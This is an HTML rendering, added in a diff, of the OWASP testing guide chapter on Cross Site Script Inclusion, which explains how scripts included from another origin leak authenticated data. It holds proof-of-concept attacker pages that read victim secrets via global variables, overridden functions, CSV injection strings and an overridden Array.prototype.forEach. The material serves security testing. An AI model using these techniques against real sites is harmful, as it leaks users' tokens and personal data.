@@ -1,0 +1,163 @@
+<meta charset=utf-8><meta name=viewport content='width=device-width'><meta name=color-scheme content='light dark'><meta http-equiv=Content-Security-Policy content="script-src 'none'"><style>body{font:16px/1.6 system-ui;max-width:52rem;margin:auto;padding:1rem}pre{overflow:auto}table{border-collapse:collapse}td,th{border:1px solid #888;padding:4px}</style><h1 id="cross-site-script-inclusion">Cross Site Script Inclusion</h1>
+<table>
+<thead>
+<tr>
+<th>ID</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>WSTG-CLNT-12</td>
+</tr>
+</tbody>
+</table>
+<h2 id="summary">Summary</h2>
+<p>Cross Site Script Inclusion (XSSI) vulnerability allows sensitive data leakage across-origin or cross-domain boundaries. Sensitive data could include authentication-related data (such as login states, cookies, auth tokens, and session IDs) or user's personal or sensitive personal data (such as email addresses, phone numbers, credit card details, and social security numbers). XSSI is a client-side attack similar to Cross Site Request Forgery (CSRF) but has a different purpose. Where CSRF uses the authenticated user context to execute certain state-changing actions inside a victim’s page (for example, transferring money to the attacker's account, modifying privileges, or resetting a password), XSSI instead uses JavaScript on the client-side to leak sensitive data from authenticated sessions.</p>
+<p>By default, websites are only allowed to access data if they are from the same origin. This is a key application security principle and governed by the same-origin policy (defined by <a href="https://datatracker.ietf.org/doc/html/rfc6454">RFC 6454</a>). An origin is defined as the combination of URI scheme (HTTP or HTTPS), hostname, and port number. However, this policy is not applicable for HTML <code>&lt;script&gt;</code> tag inclusions. This exception is necessary, as without it websites would not be able to consume third party services, perform traffic analysis, or use advertisement platforms.</p>
+<p>When the browser opens a website with <code>&lt;script&gt;</code> tags, the resources are fetched from the cross-origin domain. The resources then run in the same context as the including site or browser, which presents the opportunity to leak sensitive data. In most cases, this is achieved using JavaScript, however, the script source doesn't have to be a JavaScript file with type <code>text/javascript</code> or <code>.js</code> extension.</p>
+<p>Historical browser vulnerabilities (such as in IE9/10) allowed data leakage via detailed runtime error messages. This technique is no longer representative of modern browser behavior. By setting the charset attribute of the <code>&lt;script&gt;</code> tag, an attacker or tester can enforce UTF-16 encoding, allowing data leakage for other data formats (e.g. JSON) in some cases. For more on these attacks, see <a href="https://www.mbsd.jp/Whitepaper/xssi.pdf">Identifier based XSSI attacks</a>.</p>
+<h2 id="test-objectives">Test Objectives</h2>
+<ul>
+<li>Locate sensitive data across the system.</li>
+<li>Assess the leakage of sensitive data through various techniques.</li>
+</ul>
+<h2 id="how-to-test">How to Test</h2>
+<h3 id="samesite-cookie-considerations">SameSite Cookie Considerations</h3>
+<p>The examples below rely on the browser attaching the victim's authentication cookie to a cross-site <code>&lt;script src="..."&gt;</code> request - a subresource load, not a top-level navigation. Per the <a href="../10-Session_Management/02-Cookies_Attributes.html#samesite-attribute"><code>SameSite</code></a> behavior described in the Cookie Attributes section, <code>Lax</code> cookies are not sent on subresource requests, so by default these PoCs won't leak data in a browser that defaults to <code>Lax</code> (Chromium-based browsers, since 2020) unless the session cookie explicitly sets <code>SameSite=None; Secure</code>.</p>
+<p>This doesn't mean the underlying vulnerability is fixed - only that reproducing it now depends on the cookie's <code>SameSite</code> configuration and the browser under test. Check the <code>Set-Cookie</code> header directly. Retesting in Firefox or Safari won't help if a PoC doesn't fire: a <code>&lt;script src="..."&gt;</code> load from another site is a third-party request, and by default Firefox partitions and Safari blocks third-party cookies, so the session cookie isn't sent.</p>
+<h3 id="collect-data-using-authenticated-and-unauthenticated-user-sessions">Collect Data Using Authenticated and Unauthenticated User Sessions</h3>
+<p>Identify which endpoints are responsible for sending sensitive data, what parameters are required, and identify all relevant dynamically and statically generated JavaScript responses using authenticated user sessions. Pay special attention to sensitive data sent using <a href="https://en.wikipedia.org/wiki/JSONP">JSONP</a>. To find dynamically generated JavaScript responses, generate authenticated and unauthenticated requests, then compare them. If they're different, it means the response is dynamic; otherwise it's static. To simplify this task, a tool such as <a href="https://github.com/luh2/DetectDynamicJS">Veit Hailperin's Burp proxy plugin</a> can be used. Make sure to check other file types in addition to JavaScript; XSSI is not limited to JavaScript files alone.</p>
+<h3 id="determine-whether-the-sensitive-data-can-be-leaked-using-javascript">Determine Whether the Sensitive Data Can Be Leaked Using JavaScript</h3>
+<p>Testers should analyze code for the following vehicles for data leakage via XSSI vulnerabilities:</p>
+<ol>
+<li>Global variables</li>
+<li>Global function parameters</li>
+<li>CSV (Comma Separated Values) with quotations theft</li>
+<li>Prototype chaining using <code>this</code></li>
+</ol>
+<h3 id="1-sensitive-data-leakage-via-global-variables">1. Sensitive Data Leakage via Global Variables</h3>
+<p>An API key is stored in a JavaScript file with the URI <code>https://victim.com/internal/api.js</code> on the victim's website, <code>victim.com</code>, which is only accessible to authenticated users. An attacker configures a website, <code>attackingwebsite.com</code>, and uses the <code>&lt;script&gt;</code> tag to refer to the JavaScript file.</p>
+<p>Here are the contents of <code>https://victim.com/internal/api.js</code>:</p>
+<pre><code class="language-javascript">(function() {
+  window.secret = &quot;supersecretUserAPIkey&quot;;
+})();
+</code></pre>
+<p>The attack site, <code>attackingwebsite.com</code>, has an <code>index.html</code> with the following code:</p>
+<pre><code class="language-html">&lt;!DOCTYPE html&gt;
+&lt;html&gt;
+  &lt;head&gt;
+    &lt;title&gt;Leaking data via global variables&lt;/title&gt;
+  &lt;/head&gt;
+  &lt;body&gt;
+    &lt;h1&gt;Leaking data via global variables&lt;/h1&gt;
+    &lt;script src=&quot;https://victim.com/internal/api.js&quot;&gt;&lt;/script&gt;
+    &lt;div id=&quot;result&quot;&gt;
+    &lt;/div&gt;
+    &lt;script&gt;
+      var div = document.getElementById(&quot;result&quot;);
+      div.innerHTML = &quot;Your secret data &lt;b&gt;&quot; + window.secret + &quot;&lt;/b&gt;&quot;;
+    &lt;/script&gt;
+  &lt;/body&gt;
+&lt;/html&gt;
+</code></pre>
+<p>In this example, a victim is authenticated with <code>victim.com</code>. An attacker lures the victim to <code>attackingwebsite.com</code> through social engineering or phishing emails. The victim's browser then fetches <code>api.js</code>, resulting in the sensitive data being leaked via the global JavaScript variable and displayed using <code>innerHTML</code>.</p>
+<h3 id="2-sensitive-data-leakage-via-global-function-parameters">2. Sensitive Data Leakage via Global Function Parameters</h3>
+<p>This example is similar to the previous one, except in this case <code>attackingwebsite.com</code> uses a global JavaScript function to extract the sensitive data by overwriting the victim's global JavaScript function.</p>
+<p>Here are the contents of <code>https://victim.com/internal/api.js</code>:</p>
+<pre><code class="language-javascript">(function() {
+  var secret = &quot;supersecretAPIkey&quot;;
+  window.globalFunction(secret);
+})();
+</code></pre>
+<p>The attack site, <code>attackingwebsite.com</code>, has an <code>index.html</code> with the following code:</p>
+<pre><code class="language-html">&lt;!DOCTYPE html&gt;
+&lt;html&gt;
+  &lt;head&gt;
+    &lt;title&gt;Leaking data via global function parameters&lt;/title&gt;
+  &lt;/head&gt;
+  &lt;body&gt;
+    &lt;div id=&quot;result&quot;&gt;
+    &lt;/div&gt;
+    &lt;script&gt;
+      function globalFunction(param) {
+        var div = document.getElementById(&quot;result&quot;);
+        div.innerHTML = &quot;Your secret data: &lt;b&gt;&quot; + param + &quot;&lt;/b&gt;&quot;;
+      }
+    &lt;/script&gt;
+    &lt;script src=&quot;https://victim.com/internal/api.js&quot;&gt;&lt;/script&gt;
+  &lt;/body&gt;
+&lt;/html&gt;
+</code></pre>
+<p>There are other XSSI vulnerabilities that can result in sensitive data leakage either via JavaScript prototype chains or global function calls. For more on these attacks, see <a href="https://www.usenix.org/system/files/conference/usenixsecurity15/sec15-paper-lekies.pdf">The Unexpected Dangers of Dynamic JavaScript</a>.</p>
+<h3 id="3-sensitive-data-leakage-via-csv-with-quotations-theft">3. Sensitive Data Leakage via CSV with Quotations Theft</h3>
+<p>To leak data the attacker/tester has to be able to inject JavaScript code into the CSV data. The following example code is an excerpt from Takeshi Terada's <a href="https://www.mbsd.jp/Whitepaper/xssi.pdf">Identifier based XSSI attacks</a> whitepaper.</p>
+<pre><code class="language-text">HTTP/1.1 200 OK
+Content-Type: text/csv
+Content-Disposition: attachment; filename=&quot;a.csv&quot;
+Content-Length: xxxx
+
+1,&quot;___&quot;,&quot;aaa@a.example&quot;,&quot;03-0000-0001&quot;
+2,&quot;foo&quot;,&quot;bbb@b.example&quot;,&quot;03-0000-0002&quot;
+...
+98,&quot;bar&quot;,&quot;yyy@example.net&quot;,&quot;03-0000-0088&quot;
+99,&quot;___&quot;,&quot;zzz@example.com&quot;,&quot;03-0000-0099&quot;
+</code></pre>
+<p>In this example, using the <code>___</code> columns as injection points and inserting JavaScript strings in their place has the following result.</p>
+<pre><code class="language-text">1,&quot;\&quot;&quot;,$$$=function(){/*&quot;,&quot;aaa@a.example&quot;,&quot;03-0000-0001&quot;
+2,&quot;foo&quot;,&quot;bbb@b.example&quot;,&quot;03-0000-0002&quot;
+...
+98,&quot;bar&quot;,&quot;yyy@example.net&quot;,&quot;03-0000-0088&quot;
+99,&quot;*/}//&quot;,&quot;zzz@example.com&quot;,&quot;03-0000-0099&quot;
+</code></pre>
+<p><a href="https://blog.jeremiahgrossman.com/2006/01/advanced-web-attack-techniques-using.html">Jeremiah Grossman wrote about a similar vulnerability in Gmail</a> in 2006 that allowed the extraction of user contacts in JSON. In this case, the data was received from Gmail and parsed by the browser JavaScript engine using an unreferenced Array constructor to leak the data. An attacker could access this Array with the sensitive data by defining and overwriting the internal Array constructor like this:</p>
+<pre><code class="language-html">&lt;!DOCTYPE html&gt;
+&lt;html&gt;
+  &lt;head&gt;
+    &lt;title&gt;Leaking gmail contacts via JSON &lt;/title&gt;
+  &lt;/head&gt;
+  &lt;body&gt;
+    &lt;script&gt;
+      function Array() {
+        // steal data
+      }
+    &lt;/script&gt;
+    &lt;script src=&quot;https://mail.google.com/mail/?_url_scrubbed_&quot;&gt;&lt;/script&gt;
+  &lt;/body&gt;
+&lt;/html&gt;
+</code></pre>
+<p>This exact technique no longer works. Since ECMAScript 5, array and object literals don't call a redefined global <code>Array</code> or <code>Object</code> constructor, and a JSON response served with <code>X-Content-Type-Options: nosniff</code> is refused as a script. It's kept here for background: the same idea still applies when a cross-origin script calls a function or method the attacker can override, as in the prototype chaining case below.</p>
+<h3 id="4-sensitive-data-leakage-via-prototype-chaining-using-this">4. Sensitive Data Leakage via Prototype Chaining Using <code>this</code></h3>
+<p>In JavaScript, the <code>this</code> keyword is dynamically scoped. This means if a function is called upon an object, <code>this</code> will point to this object even though the called function might not belong to the object itself. This behavior can be used to leak data. In the following example from <a href="https://web.archive.org/web/20210107144812/http://sebastian-lekies.de/leak/">Sebastian Lekies' demonstration page</a>, the sensitive data is stored in an Array. An attacker can override <code>Array.prototype.forEach</code> with an attacker-controlled function. If some code calls the <code>forEach</code> function on an array instance that contains sensitive values, the attacker-controlled function will be invoked with <code>this</code> pointing to the object that contains the sensitive data.</p>
+<p>Here is an excerpt of a JavaScript file containing sensitive data, <code>javascript.js</code>:</p>
+<pre><code class="language-javascript">...
+(function() {
+  var secret = [&quot;578a8c7c0d8f34f5&quot;, &quot;345a8b7c9d8e34f5&quot;];
+
+  secret.forEach(function(element) {
+    // do something here
+  });  
+})();
+...
+</code></pre>
+<p>The sensitive data can be leaked with the following JavaScript code:</p>
+<pre><code class="language-html">...
+ &lt;div id=&quot;result&quot;&gt;
+
+    &lt;/div&gt;
+    &lt;script&gt;
+      Array.prototype.forEach = function(callback) {
+        var resultString = &quot;Your secret values are: &lt;b&gt;&quot;;
+        for (var i = 0, length = this.length; i &lt; length; i++) {
+          if (i &gt; 0) {
+            resultString += &quot;, &quot;;
+          }
+          resultString += this[i];
+        }
+        resultString += &quot;&lt;/b&gt;&quot;;
+        var div = document.getElementById(&quot;result&quot;);
+        div.innerHTML = resultString;
+      };
+    &lt;/script&gt;
+    &lt;script src=&quot;https://victim.com/..../javascript.js&quot;&gt;&lt;/script&gt;
+...
+</code></pre><hr><small>From github.com/OWASP/wstg, CC BY-SA 4.0. Converted to HTML; images removed.</small>
